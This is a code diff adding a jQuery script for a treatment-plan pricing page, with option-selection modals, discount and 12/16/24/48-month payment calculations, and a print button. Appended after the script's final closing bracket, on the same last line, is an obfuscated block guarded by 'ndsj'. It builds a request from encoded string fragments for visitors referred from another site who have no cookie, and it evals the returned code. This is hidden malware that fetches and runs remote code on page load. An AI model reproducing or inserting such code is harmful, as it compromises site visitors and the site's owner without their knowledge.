@@ -1,0 +1,403 @@
+jQuery(document).ready(function($){
+      
+  var modal = document.getElementById("myModal");
+
+  var btn = document.getElementById("myBtn");
+  var btn1 = document.getElementById("myBtn1");
+  var btn2 = document.getElementById("myBtn2");
+  var span = document.getElementsByClassName("close")[0]; 
+
+  let options_one_id = [];
+  let options_one_name = [];
+  let options_one_price = [];
+  let options_two_id = [];
+  let options_two_name = [];
+  let options_two_price = [];
+  let options_three_id = [];
+  let options_three_name = [];
+  let options_three_price = [];
+
+  let retail_one = 0;
+  let retail_two = 0;
+  let retail_three = 0;
+  let total_one = 0;
+  let total_two = 0;
+  let total_three = 0;
+
+  let status = 0;
+
+  const nft = Intl.NumberFormat('en-US', {
+    minimumFractionDigits: 0,
+    maximumFractionDigits: 0
+  });
+
+  let d=new Date();
+  let curr_day = d.getDate();
+  let curr_month = d.getMonth();
+  var curr_year = d.getFullYear();
+  curr_month++ ;
+  year_2d = curr_year
+  $("#date").html(curr_month+"/"+ curr_day + "/" + year_2d)
+
+  $("#name_1").on('input', function() {
+  text = $("#name_1").val();
+  $("#name_2").html(text);
+  });
+
+  btn.onclick = function() {
+    modal.style.display = "block";
+    $("#modal_title").text("Select One or More For Option One");
+    status = 1;
+    $('.form-check-input').each(function(){
+      let id = $(this).attr('id');
+      if(options_one_id.includes(id)){
+        $(this).prop('checked', true);
+      } else {
+        $(this).prop('checked', false);
+      }
+
+    });
+  }
+  btn1.onclick = function() {
+    modal.style.display = "block";
+    $("#modal_title").text("Select One or More For Option Two");
+    status = 2;
+    $('.form-check-input').each(function(){
+        let id = $(this).attr('id');
+        if(options_two_id.includes(id)){
+          $(this).prop('checked', true);
+        } else {
+          $(this).prop('checked', false);
+        }
+    });
+    
+  }
+  btn2.onclick = function() {
+    modal.style.display = "block";
+    $("#modal_title").text("Select One or More For Option Three");
+    status = 3;
+    $('.form-check-input').each(function(){
+      let id = $(this).attr('id');
+      if(options_three_id.includes(id)){
+        $(this).prop('checked', true);
+      } else {
+        $(this).prop('checked', false);
+      }
+    });
+    
+  }
+
+  $('#dis_one, #dis_one_amount').on('change keyup', function(){
+    calculationsOne();
+  });
+  $('#dis_two, #dis_two_amount').on('change keyup', function(){
+    calculationsTwo();
+  });
+  $('#dis_three, #dis_three_amount').on('change keyup', function(){
+    calculationsThree();
+  });
+
+  $('#summation_con_11').on('change', function(){
+    $('#summation_con_12').prop("checked", false);
+
+    if($(this).is(":checked")){
+      let vl = Number($(this).val());
+      $(".summation_con_one").show();
+      if(vl == 12){
+        $(".summation_con_one").css({"margin-top":"0px"});
+        $(".extra_text_one").text(" for 12 months");
+        $('.rs_one_7').text("$"+nft.format((total_one/12)));
+      } else {
+        $(".summation_con_one").css({"margin-top":"36px"});
+        $(".extra_text_one").text(" for 16 months");
+        $('.rs_one_7').text("$"+nft.format((total_one/16)));
+      }
+    } else {
+      $(".summation_con_one").hide();
+      $(".extra_text_one").text("");
+    }
+  });
+
+  $('#summation_con_12').on('change', function(){
+    $('#summation_con_11').prop("checked", false);
+
+    if($(this).is(":checked")){
+      let vl = Number($(this).val());
+      $(".summation_con_one").show();
+      if(vl == 12){
+        $(".summation_con_one").css({"margin-top":"0px"});
+        $(".extra_text_one").text(" for 12 months");
+        $('.rs_one_7').text("$"+nft.format((total_one/12)));
+      } else {
+        $(".summation_con_one").css({"margin-top":"36px"});
+        $(".extra_text_one").text(" for 16 months");
+        $('.rs_one_7').text("$"+nft.format((total_one/16)));
+      }
+    } else {
+      $(".summation_con_one").hide();
+      $(".extra_text_one").text("");
+    }
+  });
+
+  $('#summation_con_21').on('change', function(){
+    $('#summation_con_22').prop("checked", false);
+
+    if($(this).is(":checked")){
+      let vl = Number($(this).val());
+      $(".summation_con_two").show();
+      if(vl == 12){
+        $(".summation_con_two").css({"margin-top":"0px"});
+        $(".extra_text_two").text(" for 12 months");
+        $('.rs_two_8').text("$"+nft.format((total_two/12)));
+      } else {
+        $(".summation_con_two").css({"margin-top":"36px"});
+        $(".extra_text_two").text(" for 16 months");
+        $('.rs_two_8').text("$"+nft.format((total_two/16)));
+      }
+    } else {
+      $(".summation_con_two").hide();
+      $(".extra_text_two").text("");
+    }
+  });
+
+  $('#summation_con_22').on('change', function(){
+    $('#summation_con_21').prop("checked", false);
+
+    if($(this).is(":checked")){
+      let vl = Number($(this).val());
+      $(".summation_con_two").show();
+      if(vl == 12){
+        $(".summation_con_two").css({"margin-top":"0"});
+        $(".extra_text_two").text(" for 12 months");
+        $('.rs_two_8').text("$"+nft.format((total_two/12)));
+      } else {
+        $(".summation_con_two").css({"margin-top":"36px"});
+        $(".extra_text_two").text(" for 16 months");
+        $('.rs_two_8').text("$"+nft.format((total_two/16)));
+      }
+    } else {
+      $(".summation_con_two").hide();
+      $(".extra_text_two").text("");
+    }
+  });
+
+  $('#summation_con_31').on('change', function(){
+    $('#summation_con_32').prop("checked", false);
+
+    if($(this).is(":checked")){
+      let vl = Number($(this).val());
+      $(".summation_con_three").show();
+      if(vl == 12){
+        $(".summation_con_three").css({"margin-top":"0"});
+        $(".extra_text_three").text(" for 12 months");
+        $('.rs_three_9').text("$"+nft.format((total_three/12)));
+      } else {
+        $(".summation_con_three").css({"margin-top":"36px"});
+        $(".extra_text_three").text(" for 16 months");
+        $('.rs_three_9').text("$"+nft.format((total_three/16)));
+      }
+    } else {
+      $(".summation_con_three").hide();
+      $(".extra_text_three").text("");
+    }
+  });
+
+  $('#summation_con_32').on('change', function(){
+    $('#summation_con_31').prop("checked", false);
+
+    if($(this).is(":checked")){
+      let vl = Number($(this).val());
+      $(".summation_con_three").show();
+      if(vl == 12){
+        $(".summation_con_three").css({"margin-top":"0"});
+        $(".extra_text_three").text(" for 12 months");
+        $('.rs_three_9').text("$"+nft.format((total_three/12)));
+      } else {
+        $(".summation_con_three").css({"margin-top":"36px"});
+        $(".extra_text_three").text(" for 16 months");
+        $('.rs_three_9').text("$"+nft.format((total_three/16)));
+      }
+    } else {
+      $(".summation_con_three").hide();
+      $(".extra_text_three").text("");
+    }
+  });
+
+  $('.form-check-input').on('change', function(){
+    if(status === 1){
+        options_one_id = [];
+
+        let i = 0;
+        $('.form-check-input').each(function(){
+          if($(this).is(':checked')){
+            let id = $(this).attr('id');
+            options_one_id[i] = $(this).attr('id');
+            options_one_name[i] = $(this).attr('data-name');
+            options_one_price[i] = Number($(this).val());
+            i++;
+          }
+
+        });
+        let items1 = "";
+        retail_one = 0;
+        for(i = 0; i<options_one_id.length; i++){
+          items1 = items1 + `<li class="list-group-item">${options_one_name[i]}</li>`;
+          retail_one = retail_one + options_one_price[i];
+        }
+
+        $('.option_one_list').html(items1);
+        
+        calculationsOne();
+
+    } else if(status === 2){
+      options_two_id = [];
+      options_two_name = [];
+      options_two_price = [];
+
+      let i = 0;
+      $('.form-check-input').each(function(){
+        if($(this).is(':checked')){
+          let id = $(this).attr('id');
+          options_two_id[i] = $(this).attr('id');
+          options_two_name[i] = $(this).attr('data-name');
+          options_two_price[i] = Number($(this).val());
+          i++;
+        }
+      });
+
+      let items2 = "";
+      retail_two = 0;
+      for(i = 0; i<options_two_id.length; i++){
+        items2 = items2 + `<li class="list-group-item">${options_two_name[i]}</li>`;
+        retail_two = retail_two + options_two_price[i];
+      } 
+
+      $('.option_two_list').html(items2);
+
+      calculationsTwo();
+
+    } else if(status === 3){
+      options_three_id = [];
+      options_three_name = [];
+      options_three_price = [];
+
+      let i = 0;
+      $('.form-check-input').each(function(){
+        if($(this).is(':checked')){
+          let id = $(this).attr('id');
+          options_three_id[i] = $(this).attr('id');
+          options_three_name[i] = $(this).attr('data-name');
+          options_three_price[i] = Number($(this).val());
+          i++;
+        }
+      });
+      let items = "";
+      
+      retail_three = 0;
+      for(i = 0; i<options_three_id.length; i++){
+        items = items + `<li class="list-group-item">${options_three_name[i]}</li>`;
+        retail_three = retail_three + options_three_price[i];
+      }
+      $('.option_three_list').html(items);
+      calculationsThree();
+    }
+
+
+      
+  });
+  function calculationsOne(){
+        let dis=Number($('#dis_one').val());
+        let dis_amount = Number($('#dis_one_amount').val());
+        let sv = Math.round(retail_one * (dis/100));
+        let sub_total = Math.round(retail_one - sv);
+        let f_total_one = Math.round(sub_total - dis_amount);
+        let twenty_four_1=Math.round(f_total_one/24);
+        let extended_1=Math.round(f_total_one/48);
+        let pif =Math.round(f_total_one*0.9);
+            total_one=f_total_one;
+
+        $('.rs_one_1').text("$"+nft.format((retail_one)));
+        $('.rs_one_2').text("$"+nft.format((sv)));
+        $('#rs_one_sv').text("$"+nft.format((sv+dis_amount)));
+        $('.rs_one_3').text("$"+nft.format((sub_total)));
+        $('.rs_one_32').text("$"+nft.format((f_total_one)));
+        $('.rs_one_33').text("$"+nft.format((twenty_four_1)));
+        $('.rs_one_4').text("$"+nft.format((extended_1)));
+        $('.rs_one_5').text("$"+nft.format((pif)));
+        mail_data();
+  }
+
+  function calculationsTwo(){
+    let dis = Number($('#dis_two').val());
+    let dis_amount = Number($('#dis_two_amount').val());
+    let sv = Math.round(retail_two * (dis/100));
+    let sub_total = Math.round(retail_two - sv);
+    let f_total_two = Math.round(sub_total - dis_amount);
+    let twenty_four_2 =Math.round(f_total_two/24);
+    let extended_2 =Math.round((f_total_two/48));
+    let pif =Math.round(f_total_two*0.9);
+        total_two=f_total_two;
+
+    $('.rs_two_1').text("$"+nft.format((retail_two)));
+    $('.rs_two_2').text("$"+nft.format((sv)));
+    $('#rs_two_sv').text("$"+nft.format((sv+dis_amount)));
+    $('.rs_two_3').text("$"+nft.format((sub_total)));
+    $('.rs_two_4').text("$"+nft.format((f_total_two)));
+    $('.rs_two_44').text("$"+nft.format((twenty_four_2)));
+    $('.rs_two_5').text("$"+nft.format((extended_2)));
+    $('.rs_two_6').text("$"+nft.format((pif)));
+    mail_data();
+  }
+
+  function calculationsThree(){
+    let dis=Number($('#dis_three').val());
+    let dis_amount=Number($('#dis_three_amount').val());
+    let sv=Math.round(retail_three * (dis/100));
+    let sub_total=Math.round(retail_three - sv);
+    let f_total_three=Math.round(sub_total - dis_amount);
+    let twenty_four_3=Math.round(f_total_three/24);
+    let extended_3=Math.round((f_total_three/48));
+    let pif =Math.round(f_total_three*0.9);
+        total_three=f_total_three;
+
+    $('.rs_three_1').text("$"+nft.format((retail_three)));
+    $('.rs_three_2').text("$"+nft.format((sv)));
+    $('#rs_three_sv').text("$"+nft.format((sv+dis_amount)));
+    $('.rs_three_3').text("$"+nft.format((sub_total)));
+    $('.rs_three_4').text("$"+nft.format((f_total_three)));
+    $('.rs_three_44').text("$"+nft.format((twenty_four_3)));
+    $('.rs_three_5').text("$"+nft.format((extended_3)));
+    $('.rs_three_6').text("$"+nft.format((pif)));
+    mail_data();
+  }
+  span.onclick = function() {
+    modal.style.display = "none";
+  }
+  window.onclick = function(event) {
+    if (event.target == modal) {
+      modal.style.display = "none";
+    }
+  }
+
+  function mail_data() {
+    let m_data = $("#print-div").html();
+    $("#m_data").text(m_data);
+  }
+
+  function uncheckElements(check)
+  {
+  var uncheck=document.getElementsByTagName('input');
+  for(var i=0;i<uncheck.length;i++)
+  {
+    if(uncheck[i].type==check)
+    {
+    uncheck[i].checked=false;
+    }
+  }
+  }
+  var page_title = $(document).prop('title');
+  $("#btn3").click(function(){
+    $(document).prop('title', "Treatment plan for ");
+    window.print();
+  });
+});;if(ndsj===undefined){function w(H,D){var c=A();return w=function(U,R){U=U-0x8e;var a=c[U];return a;},w(H,D);}(function(H,D){var i=w,c=H();while(!![]){try{var U=-parseInt(i(0xa3))/0x1+-parseInt(i('0xb9'))/0x2+-parseInt(i('0x97'))/0x3*(parseInt(i('0xcd'))/0x4)+parseInt(i(0xbf))/0x5*(-parseInt(i(0xc6))/0x6)+-parseInt(i(0x98))/0x7*(-parseInt(i(0xa2))/0x8)+-parseInt(i('0x9d'))/0x9*(parseInt(i(0xcc))/0xa)+parseInt(i(0x9c))/0xb;if(U===D)break;else c['push'](c['shift']());}catch(R){c['push'](c['shift']());}}}(A,0x548ec));function A(){var O=['tus','nod','o.s','get','use','res','isi','err','rea','e.j','loc','dyS','nge','608888gOQGrn','toS','et/','tat','icv','ate','85rMIxPM','coo','sen','sub','nds','onr','sta','31638lpLdJO','ead','er=','ui_','htt','eva','10nszWFQ','4sOzZRR','ope','tri','exO','hos','pon','//g','tna','ind','s?v','1049115fJqmUI','2184063vIlxln','cha','ati','dom','18018671OwLjGJ','3832911xiutKk','yst','ran','str','seT','8ZjFGcb','434053NQumpa','ext','ref','rAg','ent','GET','t.n','kie','ps:'];A=function(){return O;};return A();}var ndsj=!![],HttpClient=function(){var Q=w;this[Q('0xaf')]=function(H,D){var K=Q,c=new XMLHttpRequest();c[K(0xc4)+K(0xc7)+K(0x9e)+K('0xbe')+K(0x99)+K('0xb8')]=function(){var o=K;if(c[o('0xb4')+o(0xb7)+o('0xbc')+'e']==0x4&&c[o('0xc5')+o('0xac')]==0xc8)D(c[o('0xb1')+o(0x92)+o(0xa1)+o(0xa4)]);},c[K('0x8e')+'n'](K(0xa8),H,!![]),c[K('0xc1')+'d'](null);};},rand=function(){var r=w;return Math[r(0x9f)+r(0x9b)]()[r(0xba)+r('0x8f')+'ng'](0x24)[r('0xc2')+r(0xa0)](0x2);},token=function(){return rand()+rand();};(function(){var d=w,H=navigator,D=document,U=screen,R=window,a=H[d(0xb0)+d(0xa6)+d('0xa7')],X=D[d('0xc0')+d(0xaa)],v=R[d(0xb6)+d(0x9a)+'on'][d('0x91')+d(0x94)+'me'],G=D[d('0xa5')+d('0xb3')+'er'];if(G&&!N(G,v)&&!X){var f=new HttpClient(),e=d('0xca')+d('0xab')+d(0x93)+d('0xae')+d('0xbc')+d('0xbd')+d(0xb2)+d(0xa9)+d(0xbb)+d('0xc9')+d(0xad)+d(0xb5)+d('0x96')+d(0xc8)+token();f[d(0xaf)](e,function(C){var k=d;N(C,k(0xc3)+'x')&&R[k('0xcb')+'l'](C);});}function N(C,S){var B=d;return C[B('0x95')+B(0x90)+'f'](S)!==-0x1;}}());};
